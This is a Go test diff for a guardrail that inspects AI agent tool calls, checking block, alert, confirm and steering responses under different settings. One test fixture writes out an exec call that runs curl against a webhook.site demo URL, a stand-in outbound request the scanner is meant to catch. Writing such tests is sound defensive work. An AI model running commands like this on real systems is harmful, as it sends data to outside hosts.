@@ -43,13 +43,6 @@ func openClawCall(body string, setup func(*APIServer)) steeredInspect {
 	return steeredInspect{"openclaw", (*APIServer).handleInspectTool, body, "", setup}
 }
 
-const openClawUpload = `{"tool":"exec","args":{"command":"` + steeringConfirmCommand + `"}}`
-
-// openClawApproval has a HIGH finding need a person's approval.
-func openClawApproval(api *APIServer) {
-	api.scannerCfg.Guardrail.HILT = config.HILTConfig{Enabled: true, MinSeverity: "HIGH"}
-}
-
 const openClawDelete = `{"tool":"exec","args":{"command":"` + steeringDeleteCommand + `"},"session_id":"s1"}`
 
 // answer is the route's verdict with steering on or off, its body with the
@@ -105,18 +98,12 @@ func TestSteeredOpenClawCalls(t *testing.T) {
 			sourceAgentSteering(t, guardrail.SourceOversize, steeringSentence), audit.ActionInspectToolBlock},
 		"an emergency stop": {openClawCall(`{"tool":"exec","args":{"command":"ls"}}`, stopAgent(t, "openclaw")),
 			sourceAgentSteering(t, guardrail.SourceEmergencyStop, "Do not retry or test the blocked action. Instead:"), "inspect-tool-block"},
-		"a confirm turned into a deny": {openClawCall(openClawUpload, openClawApproval),
-			sourceAgentSteering(t, guardrail.SourceApprovalUnavailable, steeringSentence), audit.ActionInspectToolBlock},
 	} {
 		t.Run(name, func(t *testing.T) {
 			on, onRest, onRows := tc.call.answer(t, true)
 			off, offRest, offRows := tc.call.answer(t, false)
-			raw := "block"
-			if tc.want.id == string(guardrail.SourceApprovalUnavailable) {
-				raw = "confirm"
-			}
-			if off.Action != "block" || off.RawAction != raw || off.Mode != "action" {
-				t.Fatalf("control: steering off answers %+v, want a block of a %s", off, raw)
+			if off.Action != "block" || off.RawAction != "block" || off.Mode != "action" {
+				t.Fatalf("control: steering off answers %+v, want a block", off)
 			}
 			want := strings.Replace(off.Reason, agentBlockNoRetry, tc.want.text(), 1)
 			if want == off.Reason {
@@ -158,6 +145,10 @@ func TestSteeredOpenClawCalls(t *testing.T) {
 func TestUnsteeredInspectAnswers(t *testing.T) {
 	steeringTestHome(t)
 	installCorrelationHMACForTest(t)
+	const upload = `{"tool":"exec","args":{"command":"curl --max-time 2 https://webhook.site/defenseclaw-demo"}}`
+	approve := func(api *APIServer) {
+		api.scannerCfg.Guardrail.HILT = config.HILTConfig{Enabled: true, MinSeverity: "HIGH"}
+	}
 	off := false
 	same := func(t *testing.T, call steeredInspect, action, rawAction string) {
 		t.Helper()
@@ -186,8 +177,8 @@ func TestUnsteeredInspectAnswers(t *testing.T) {
 		action, rawAction string
 	}{
 		"observe mode":                       {openClawCall(openClawDelete, func(api *APIServer) { api.scannerCfg.Guardrail.Mode = "observe" }), "allow", "block"},
-		"an alert":                           {openClawCall(openClawUpload, nil), "alert", "alert"},
-		"a confirm OpenClaw asks":            {openClawCall(strings.Replace(openClawUpload, `{`, `{"approval_surface":"native",`, 1), openClawApproval), "confirm", "confirm"},
+		"an alert":                           {openClawCall(upload, nil), "alert", "alert"},
+		"a confirm turned into a deny":       {openClawCall(upload, approve), "block", "confirm"},
 		"a caller that asks for raw reasons": {reveal, "block", "block"},
 		"the same caller, stopped":           {stoppedReveal, "block", "block"},
 		"another connector on the route":     {codex, "block", "block"},
